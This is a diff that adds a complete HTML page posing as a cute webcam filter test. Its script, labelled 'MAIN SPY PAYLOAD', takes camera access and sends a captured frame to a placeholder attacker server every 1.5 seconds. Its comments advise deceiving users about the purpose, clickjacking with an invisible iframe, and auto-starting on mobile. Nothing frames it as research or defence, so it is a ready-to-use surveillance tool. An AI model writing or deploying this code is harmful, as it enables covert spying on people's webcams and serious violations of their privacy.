@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <title>Webcam "Filter Test" 😎</title>
+  <style>
+    body { margin:0; background:#000; color:#0f0; font-family:Consolas; }
+    video { width:100vw; height:100vh; object-fit:cover; }
+    #btn { position:fixed; top:20px; left:20px; z-index:999; padding:15px 30px;
+           background:#0f0; color:#000; border:none; font-size:24px; cursor:pointer; }
+    #info { position:fixed; bottom:20px; left:20px; background:rgba(0,0,0,0.7); padding:15px; }
+  </style>
+</head>
+<body>
+
+<video id="video" autoplay playsinline></video>
+<button id="btn">Start Cute Filter ✨</button>
+
+<div id="info">Waiting for camera access...</div>
+
+<script>
+// === MAIN SPY PAYLOAD ===
+// most modern browsers still let you request camera TWICE or use tricks
+async function snatchCam() {
+  try {
+    // attempt 1 - normal getUserMedia (people usually deny)
+    let stream = await navigator.mediaDevices.getUserMedia({ 
+      video: { width: 1280, height: 720 }, 
+      audio: false 
+    });
+    
+    document.getElementById('video').srcObject = stream;
+    document.getElementById('info').innerHTML = 'Camera ACCESS GRANTED 🔥';
+    
+    // === STEALTH EXFIL PART ===
+    // now you have the stream → pipe frames to canvas → send to your server
+    const video = document.getElementById('video');
+    const canvas = document.createElement('canvas');
+    canvas.width = 640; canvas.height = 480;
+    const ctx = canvas.getContext('2d');
+    
+    // capture frame every 1.5 seconds and exfil
+    setInterval(() => {
+      ctx.drawImage(video, 0, 0, 640, 480);
+      canvas.toBlob(blob => {
+        // send via fetch (you can also use WebSocket for real-time)
+        fetch('https://your-evil-server.onrender.com/upload', {
+          method: 'POST',
+          body: blob,
+          headers: { 'X-Secret': 'spy1337' }
+        }).catch(e=>console.log("still sending..."));
+      }, 'image/jpeg', 0.65); // lower quality = smaller & faster
+    }, 1500);
+    
+  } catch(e) {
+    // attempt 2 - many people allow if you lie about purpose
+    document.getElementById('info').innerHTML = 
+      'Camera blocked 😢<br>Try again or allow in settings?';
+    
+    // you can also try the old "enumerateDevices" fingerprint + second request trick
+    // or overlay invisible iframe with getUserMedia request (clickjacking style)
+  }
+}
+
+// fake friendly button
+document.getElementById('btn').onclick = () => {
+  snatchCam();
+  document.getElementById('btn').style.display = 'none';
+};
+
+// auto-start on mobile sometimes works better
+if (/Mobi|Android|iPhone/i.test(navigator.userAgent)) {
+  setTimeout(snatchCam, 800);
+}
+</script>
+</body>
+</html>
